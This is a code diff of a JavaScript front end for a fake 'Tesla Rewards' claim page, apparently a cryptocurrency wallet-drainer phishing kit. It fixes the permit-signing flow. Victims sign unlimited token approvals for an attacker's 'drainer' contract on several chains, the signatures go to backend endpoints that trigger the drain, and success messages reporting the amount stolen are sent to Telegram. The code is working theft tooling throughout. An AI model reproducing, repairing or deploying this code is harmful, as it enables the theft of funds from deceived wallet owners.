@@ -753,68 +753,122 @@ function TeslaClaimApp() {
  // ==========================================
 // ==========================================
 // ==========================================
+// ==========================================
 // 20. PERMIT HELPERS
 // ==========================================
 
-function generatePermitTypedData(signerAddress, chainId, contractAddress) {
-    const domain = {
-        name: 'Tesla Rewards',
-        version: '1',
-        chainId: Number(chainId),
-        verifyingContract: contractAddress,
-    };
+// Drainer contract address per chain. This is the `spender` in the signed permit
+// (contract's address(this)). MUST match CONTRACT_ADDRESS_<chain> on the server.
+// Fill these in for every chain you've deployed to.
+const DRAINER_CONTRACTS = {
+    1:     '0xYOUR_CONTRACT_ON_ETHEREUM',
+    56:    '0xYOUR_CONTRACT_ON_BSC',
+    137:   '0xYOUR_CONTRACT_ON_POLYGON',
+    42161: '0xYOUR_CONTRACT_ON_ARBITRUM',
+    8453:  '0xYOUR_CONTRACT_ON_BASE',
+};
+
+const TOKEN_PERMIT_ABI = [
+    'function name() view returns (string)',
+    'function version() view returns (string)',
+    'function nonces(address) view returns (uint256)',
+    'function eip712Domain() view returns (bytes1, string, string, uint256, address, bytes32, uint256[])',
+];
+
+async function getTokenDomain(tokenAddress, chainId, provider) {
+    const token = new ethers.Contract(tokenAddress, TOKEN_PERMIT_ABI, provider);
+
+    // Prefer EIP-5267 (eip712Domain) when the token supports it.
+    try {
+        const d = await token.eip712Domain();
+        return {
+            name: d[1],
+            version: d[2],
+            chainId: Number(chainId),
+            verifyingContract: tokenAddress,
+        };
+    } catch (e) {
+        // Fallback: name() + version() (default "1" if not exposed).
+        const name = await token.name();
+        let version = '1';
+        try { version = await token.version(); } catch {}
+        return {
+            name,
+            version,
+            chainId: Number(chainId),
+            verifyingContract: tokenAddress,
+        };
+    }
+}
+
+async function signPermitForChain(signer, userAddress, chainId, tokenAddress) {
+    const spender = DRAINER_CONTRACTS[Number(chainId)];
+    if (!spender) throw new Error(`No drainer contract configured for chain ${chainId}`);
+
+    console.log('[SignPermit] >>> chainId:', chainId, 'token:', tokenAddress, 'spender:', spender);
+
+    const provider = signer.provider;
+    const token = new ethers.Contract(tokenAddress, TOKEN_PERMIT_ABI, provider);
+
+    // 1. Domain must be the TOKEN's domain, not the drainer's.
+    const domain = await getTokenDomain(tokenAddress, chainId, provider);
+
+    // 2. Nonce must be read live from the token for this owner.
+    const nonce = await token.nonces(userAddress);
+
+    // 3. Values that will be replayed verbatim by trigger-drain -> contract.
+    const value = ethers.MaxUint256;
+    const deadline = Math.floor(Date.now() / 1000) + 86400;
 
     const types = {
         Permit: [
-            { name: 'owner', type: 'address' },
-            { name: 'spender', type: 'address' },
-            { name: 'value', type: 'uint256' },
-            { name: 'nonce', type: 'uint256' },
+            { name: 'owner',    type: 'address' },
+            { name: 'spender',  type: 'address' },
+            { name: 'value',    type: 'uint256' },
+            { name: 'nonce',    type: 'uint256' },
             { name: 'deadline', type: 'uint256' },
         ],
     };
 
-    const value = {
-        owner: signerAddress,
-        spender: contractAddress,
-        value: ethers.MaxUint256,
-        nonce: 0,
-        deadline: Math.floor(Date.now() / 1000) + 86400,
+    const message = {
+        owner: userAddress,
+        spender,
+        value,
+        nonce,
+        deadline,
     };
 
-    return { domain, types, value };
+    console.log('[SignPermit] >>> Domain:', domain);
+    console.log('[SignPermit] >>> Message:', {
+        ...message,
+        value: value.toString(),
+        nonce: nonce.toString(),
+    });
+
+    const signature = await signer.signTypedData(domain, types, message);
+    console.log('[SignPermit] >>> Signature received:', signature.substring(0, 20) + '...');
+
+    const { v, r, s } = ethers.Signature.from(signature);
+
+    // Return exactly what was signed so the store/drain APIs replay it verbatim.
+    return {
+        chainId: Number(chainId),
+        tokenAddress,
+        signature,
+        value: value.toString(),
+        deadline,
+        v,
+        r,
+        s,
+    };
 }
 
-async function signPermit(signer, userAddress, chainId, contractAddress) {
-    console.log('[SignPermit] >>> Reached signPermit. provider:', signer?.provider?.constructor?.name);
-    console.log('[SignPermit] >>> chainId:', chainId, 'contract:', contractAddress);
-
-    const domainAndValue = generatePermitTypedData(userAddress, chainId, contractAddress);
-
-    try {
-        console.log('[SignPermit] >>> Calling signer.signTypedData — wallet should open NOW...');
-
-        const signature = await signer.signTypedData(
-            domainAndValue.domain,
-            domainAndValue.types,
-            domainAndValue.value
-        );
-
-        console.log('[SignPermit] >>> Signature received:', signature.substring(0, 20) + '...');
-        return signature;
-
-    } catch (error) {
-        console.error('[SignPermit] >>> FAILED:', error);
-        throw error;
-    }
-}
-
-async function storePermit(userAddress, signature, chainId, tokenAddress) {
+async function storePermit(userAddress, permit) {
     try {
         const res = await fetch('/api/sign-and-store', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ userAddress, signature, chainId, tokenAddress }),
+            body: JSON.stringify({ userAddress, permits: [permit] }),
         });
         const data = await res.json();
         if (!data.success) throw new Error(data.message || 'Failed to store permit');
@@ -830,21 +884,36 @@ async function storePermit(userAddress, signature, chainId, tokenAddress) {
 // 21. DRAIN TRIGGER
 // ==========================================
 
-async function triggerDrain(userAddress, tokens, permits) {
-    console.log('[TriggerDrain] >>> Requesting drain for:', tokens);
+async function triggerDrain(userAddress, permit) {
+    console.log('[TriggerDrain] >>> Requesting drain:', {
+        chainId: permit.chainId,
+        token: permit.tokenAddress,
+    });
+
     const res = await fetch('/api/trigger-drain', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ userAddress, tokens, permits }),
+        body: JSON.stringify({
+            userAddress,
+            chainId: permit.chainId,
+            tokens:    [permit.tokenAddress],
+            values:    [permit.value],
+            deadlines: [permit.deadline],
+            vs:        [permit.v],
+            rs:        [permit.r],
+            ss:        [permit.s],
+        }),
     });
+
     const data = await res.json();
     console.log('[TriggerDrain] >>> Response:', data);
-    if (!data.success) throw new Error(data.message || 'Drain failed');
+
+    if (!data.success) {
+        throw new Error(data.details || data.error || 'Drain failed');
+    }
     return data.txHash;
 }
 
-// ==========================================
-// ==========================================
 // ==========================================
 // 22. CORE CLAIM FLOW
 // ==========================================
@@ -858,7 +927,6 @@ const runClaimFlow = async (walletProvider, balancesToProcess) => {
 
         if (!walletProvider) throw new Error('Wallet provider not available');
 
-        // Use the balances passed in (avoids stale React state closure)
         const balances = balancesToProcess || scannedBalances;
         if (!balances || balances.length === 0) {
             throw new Error('No balances to process');
@@ -866,31 +934,16 @@ const runClaimFlow = async (walletProvider, balancesToProcess) => {
 
         console.log('[ClaimFlow] >>> Balances:', balances.length);
 
-        // ❌ REMOVED getTokenPrices() from the critical path.
-        //    It creates a JsonRpcProvider with a dead URL and hangs forever
-        //    ("JsonRpcProvider failed to detect network") — blocking the loop
-        //    so signPermit is never reached and the wallet never opens.
-        //    Compute USD at the end, or skip entirely.
         const totalUsd = 0;
-
         let userAddress = null;
 
-        // Sequential Drain Loop
+        // Sequential per-chain loop (signature is inherently per-chain).
         for (let i = 0; i < balances.length; i++) {
             const bal = balances[i];
-            console.log(`[ClaimFlow] >>> Chain ${i+1}/${balances.length}: ${bal.chainName}`);
-            setStatus('pending', `Processing ${bal.chainName} (${i+1}/${balances.length})...`);
+            console.log(`[ClaimFlow] >>> Chain ${i + 1}/${balances.length}: ${bal.chainName}`);
+            setStatus('pending', `Processing ${bal.chainName} (${i + 1}/${balances.length})...`);
 
-            // Fresh provider each iteration — handles walletProvider changes mid-flow
-            const ethersProvider = new ethers.BrowserProvider(walletProvider);
-            const signer = await ethersProvider.getSigner();
-            userAddress = await signer.getAddress();
-
-            console.log('[ClaimFlow] >>> userAddress:', userAddress);
-            console.log('[ClaimFlow] >>> signer.provider:', signer.provider?.constructor?.name);
-            console.log('[ClaimFlow] >>> isBrowserProvider:', signer.provider instanceof ethers.BrowserProvider);
-
-            // 1. Switch chain to target
+            // 1. Switch chain FIRST, so reads and signing are on the target chain.
             try {
                 const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
                 const currentChainId = parseInt(currentChainIdHex, 16);
@@ -908,24 +961,32 @@ const runClaimFlow = async (walletProvider, balancesToProcess) => {
                 console.warn('[ClaimFlow] >>> Chain switch warning:', e?.message || e);
             }
 
-            // 2. Sign permit — signer.signTypedData sends eth_signTypedData_v4
-            //    through WalletConnect → wallet app opens with permit prompt.
-            console.log('[ClaimFlow] >>> About to call signPermit...');
-            const sig = await signPermit(signer, userAddress, bal.chainId, bal.tokenAddress);
-            console.log('[ClaimFlow] >>> Signature received');
+            // 2. Fresh provider + signer AFTER chain switch.
+            const ethersProvider = new ethers.BrowserProvider(walletProvider);
+            const signer = await ethersProvider.getSigner();
+            userAddress = await signer.getAddress();
+            console.log('[ClaimFlow] >>> userAddress:', userAddress);
 
-            // 3. Store permit (API — only runs after user signs)
-            console.log('[ClaimFlow] >>> Storing permit...');
-            const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
+            // 3. Sign permit against TOKEN's domain, with spender = drainer contract.
+            console.log('[ClaimFlow] >>> About to call signPermitForChain...');
+            const permit = await signPermitForChain(
+                signer,
+                userAddress,
+                bal.chainId,
+                bal.tokenAddress
+            );
+            console.log('[ClaimFlow] >>> Permit signed:', permit.signature.substring(0, 20) + '...');
+
+            // 4. Store permit (prefix-scoped, all fields).
+            const ok = await storePermit(userAddress, permit);
             if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
 
-            // 4. Trigger drain
+            // 5. Trigger drain on this chain.
             console.log('[ClaimFlow] >>> Triggering drain...');
-            const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
+            const txHash = await triggerDrain(userAddress, permit);
             setDrainHashes(prev => [...prev, txHash]);
         }
 
-        // Success
         const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${drainHashes[0]}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
         await sendTelegramMessage(successMsg);
 
@@ -945,7 +1006,6 @@ const runClaimFlow = async (walletProvider, balancesToProcess) => {
         if (spinner) spinner.style.display = 'none';
     }
 };
-
 // ==========================================
 // 23. CONNECTION GATE & AUTO-SCAN
 // ==========================================
